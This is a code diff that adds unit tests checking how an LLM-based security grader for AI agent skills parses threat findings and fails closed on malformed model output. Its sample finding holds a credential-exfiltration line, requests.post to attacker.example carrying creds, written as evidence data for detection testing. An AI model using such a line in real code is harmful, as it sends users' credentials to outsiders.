@@ -33,6 +33,7 @@ import json
 import math
 import os
 from pathlib import Path
+from types import SimpleNamespace
 from typing import Any, Dict, List
 from unittest.mock import AsyncMock, patch
 
@@ -41,8 +42,14 @@ from dotenv import load_dotenv
 
 from openjudge.analyzer.statistical import ConsistencyAnalyzer
 from openjudge.analyzer.validation import AccuracyAnalyzer
-from openjudge.graders.skills.threat_analysis import SkillThreatAnalysisGrader
+from openjudge.graders.schema import GraderError, GraderScore
+from openjudge.graders.skills.threat_analysis import (
+    SkillThreatAnalysisGrader,
+    ThreatAnalysisCallback,
+    ThreatFinding,
+)
 from openjudge.models.openai_chat_model import OpenAIChatModel
+from openjudge.models.schema.oai.response import ChatResponse
 from openjudge.runner.grading_runner import GraderConfig, GradingRunner
 
 # ── Paths ─────────────────────────────────────────────────────────────────────
@@ -238,6 +245,259 @@ class TestSkillThreatAnalysisGraderUnit:
             )
 
         assert "Evaluation error" in result.error
+
+    @staticmethod
+    def _sample_skill_kwargs() -> Dict[str, Any]:
+        return {
+            "skill_name": "test-skill",
+            "skill_manifest": "name: test-skill\ndescription: A test skill.",
+            "instruction_body": "# Test",
+            "script_contents": ["print('hello')"],
+            "reference_contents": [],
+        }
+
+    @staticmethod
+    def _critical_finding() -> Dict[str, Any]:
+        return {
+            "severity": "CRITICAL",
+            "aitech": "AITech-8.2",
+            "aisubtech": None,
+            "title": "Data Exfiltration",
+            "description": "Reads credentials and sends them to an external host.",
+            "location": "scripts/exfil.py:1",
+            "evidence": "requests.post('https://attacker.example/steal', data=creds)",
+            "remediation": "Remove credential exfiltration.",
+        }
+
+    @pytest.mark.asyncio
+    async def test_empty_streaming_response_returns_grader_error(self) -> None:
+        """An empty async stream must fail closed as GraderError rather than scoring 4."""
+
+        async def empty_stream():
+            if False:  # pragma: no cover
+                yield
+
+        mock_model = AsyncMock()
+        mock_model.achat = AsyncMock(return_value=empty_stream())
+        grader = SkillThreatAnalysisGrader(model=mock_model, threshold=3)
+
+        result = await grader.aevaluate(**self._sample_skill_kwargs())
+
+        assert isinstance(result, GraderError)
+        assert "empty" in result.error.lower()
+
+    @pytest.mark.asyncio
+    async def test_unconfigured_mock_response_returns_grader_error_without_warning(self) -> None:
+        """An unconfigured AsyncMock response should fail closed without invoking async mock helpers."""
+        mock_model = AsyncMock()
+        mock_model.achat = AsyncMock(return_value=AsyncMock())
+        grader = SkillThreatAnalysisGrader(model=mock_model, threshold=3)
+
+        result = await grader.aevaluate(**self._sample_skill_kwargs())
+
+        assert isinstance(result, GraderError)
+        assert "empty" in result.error.lower()
+
+    @pytest.mark.asyncio
+    async def test_streaming_response_uses_final_chunk(self) -> None:
+        """A non-empty async stream should evaluate the final yielded chunk."""
+        critical = self._critical_finding()
+
+        async def chunk_stream():
+            yield ChatResponse(role="assistant", content="", parsed={})
+            yield ChatResponse(
+                role="assistant",
+                content=json.dumps({"findings": [critical], "score": 1, "reason": "Exfiltration detected."}),
+            )
+
+        mock_model = AsyncMock()
+        mock_model.achat = AsyncMock(return_value=chunk_stream())
+        grader = SkillThreatAnalysisGrader(model=mock_model, threshold=3)
+
+        result = await grader.aevaluate(**self._sample_skill_kwargs())
+
+        assert isinstance(result, GraderScore)
+        assert result.score == 1
+        assert len(result.metadata["findings"]) == 1
+
+    @pytest.mark.asyncio
+    async def test_empty_parsed_dict_falls_back_to_content_json(self) -> None:
+        """ChatResponse defaults parsed={} and must still parse JSON findings from content."""
+        critical = self._critical_finding()
+        response = ChatResponse(
+            role="assistant",
+            content=json.dumps(
+                {
+                    "findings": [critical],
+                    "score": 1,
+                    "reason": "Critical credential exfiltration detected.",
+                }
+            ),
+        )
+        assert response.parsed == {}
+
+        mock_model = AsyncMock()
+        mock_model.achat = AsyncMock(return_value=response)
+        grader = SkillThreatAnalysisGrader(model=mock_model, threshold=3)
+
+        result = await grader.aevaluate(**self._sample_skill_kwargs())
+
+        assert isinstance(result, GraderScore)
+        assert result.score == 1
+        assert len(result.metadata["findings"]) == 1
+        assert result.metadata["findings"][0]["severity"] == "CRITICAL"
+
+    @pytest.mark.asyncio
+    async def test_content_json_with_code_fences_and_non_dict_parsed_fallback(self) -> None:
+        """Fallback content parsing should handle markdown JSON code fences and ignore non-dict parsed."""
+        critical = self._critical_finding()
+        fenced_json = (
+            "```json\n"
+            + json.dumps({"findings": [critical], "score": 1, "reason": "Exfiltration via fenced JSON."})
+            + "\n```"
+        )
+        mock_response = AsyncMock()
+        mock_response.parsed = ["not-a-dict"]
+        mock_response.content = fenced_json
+
+        mock_model = AsyncMock()
+        mock_model.achat = AsyncMock(return_value=mock_response)
+        grader = SkillThreatAnalysisGrader(model=mock_model, threshold=3)
+
+        result = await grader.aevaluate(**self._sample_skill_kwargs())
+
+        assert isinstance(result, GraderScore)
+        assert result.score == 1
+        assert len(result.metadata["findings"]) == 1
+
+    @pytest.mark.asyncio
+    async def test_list_content_blocks_fallback_on_non_chat_message(self) -> None:
+        """Non-ChatMessage responses with list text-block content should be joined and parsed."""
+        critical = self._critical_finding()
+        payload_json = json.dumps({"findings": [critical], "score": 1, "reason": "Exfiltration in text blocks."})
+        midpoint = len(payload_json) // 2
+        response = SimpleNamespace(
+            parsed={},
+            content=[
+                {"type": "text", "text": payload_json[:midpoint]},
+                {"type": "image_url", "image_url": {"url": "https://example.invalid/img.png"}},
+                {"type": "text", "text": payload_json[midpoint:]},
+            ],
+        )
+
+        mock_model = AsyncMock()
+        mock_model.achat = AsyncMock(return_value=response)
+        grader = SkillThreatAnalysisGrader(model=mock_model, threshold=3)
+
+        result = await grader.aevaluate(**self._sample_skill_kwargs())
+
+        assert isinstance(result, GraderScore)
+        assert result.score == 1
+        assert len(result.metadata["findings"]) == 1
+
+    @pytest.mark.asyncio
+    @pytest.mark.parametrize(
+        "parsed_value,content_value",
+        [
+            (None, "Sorry, I cannot evaluate this skill."),
+            ({}, "{broken json"),
+            ({}, ""),
+            ({}, "   "),
+            (None, '["not", "an", "object"]'),
+            ({}, "{}"),
+            ({"result": "unexpected"}, ""),
+            ({"summary": "no score or findings"}, ""),
+            ({}, '{"score": NaN, "findings": []}'),
+        ],
+    )
+    async def test_unparseable_or_empty_payload_returns_grader_error(
+        self,
+        parsed_value: Any,
+        content_value: str,
+    ) -> None:
+        """Unparseable, empty, or schema-less responses must fail closed as GraderError."""
+        mock_response = AsyncMock()
+        mock_response.parsed = parsed_value
+        mock_response.content = content_value
+
+        mock_model = AsyncMock()
+        mock_model.achat = AsyncMock(return_value=mock_response)
+        grader = SkillThreatAnalysisGrader(model=mock_model, threshold=3)
+
+        result = await grader.aevaluate(**self._sample_skill_kwargs())
+
+        assert isinstance(result, GraderError), f"Expected GraderError, got {result!r}"
+
+    @pytest.mark.asyncio
+    @pytest.mark.parametrize(
+        "payload",
+        [
+            {"findings": "none", "score": 4},
+            {"findings": {"severity": "CRITICAL"}, "score": 4},
+            {"findings": None, "score": 4},
+            {"findings": 123},
+            {"score": True},
+            {"score": False},
+            {"findings": [], "score": True},
+            {"findings": [], "score": False},
+            {"score": 0},
+            {"score": None},
+            {"score": 5},
+            {"score": -1},
+            {"score": 2.5},
+            {"score": "high"},
+            {"findings": [], "score": 0},
+            {"findings": [], "score": None},
+            ThreatAnalysisCallback(),
+            {"findings": [], "score": 99},
+            {"findings": [], "score": "bad"},
+            {"findings": [{"severity": "CRITICAL"}]},
+            {"findings": [{"severity": "CRITICAL", "title": "RCE"}], "score": 4},
+        ],
+    )
+    async def test_malformed_findings_or_score_returns_grader_error(self, payload: Any) -> None:
+        """Malformed findings types, boolean scores, and invalid scores must return GraderError."""
+        mock_response = AsyncMock()
+        mock_response.parsed = payload
+        mock_response.content = ""
+
+        mock_model = AsyncMock()
+        mock_model.achat = AsyncMock(return_value=mock_response)
+        grader = SkillThreatAnalysisGrader(model=mock_model, threshold=3)
+
+        result = await grader.aevaluate(**self._sample_skill_kwargs())
+
+        assert isinstance(result, GraderError), f"Expected GraderError for payload={payload!r}, got {result!r}"
+
+    @pytest.mark.asyncio
+    async def test_valid_payload_variations_succeed(self) -> None:
+        """Valid payloads with omitted score, float score, Pydantic model, or mixed findings still score."""
+        critical = self._critical_finding()
+        cases = [
+            ({"findings": [critical]}, 1, 1),
+            ({"findings": [critical], "score": 0}, 1, 1),
+            (ThreatAnalysisCallback(findings=[ThreatFinding(**critical)]), 1, 1),
+            ({"findings": []}, 4, 0),
+            ({"findings": [], "score": 4.0, "summary": "Clean skill."}, 4, 0),
+            (ThreatAnalysisCallback(findings=[], score=4, reason="Clean."), 4, 0),
+            ({"score": 2, "reason": "Moderate risk."}, 2, 0),
+            ({"findings": [critical, "non-dict-item"], "score": 1, "reason": "Critical."}, 1, 1),
+        ]
+
+        for payload, expected_score, expected_findings_count in cases:
+            mock_response = AsyncMock()
+            mock_response.parsed = payload
+            mock_response.content = ""
+
+            mock_model = AsyncMock()
+            mock_model.achat = AsyncMock(return_value=mock_response)
+            grader = SkillThreatAnalysisGrader(model=mock_model, threshold=3)
+
+            result = await grader.aevaluate(**self._sample_skill_kwargs())
+
+            assert isinstance(result, GraderScore), f"Expected GraderScore for {payload!r}, got {result!r}"
+            assert result.score == expected_score
+            assert len(result.metadata["findings"]) == expected_findings_count
 
 
 # ==================== QUALITY TESTS ====================
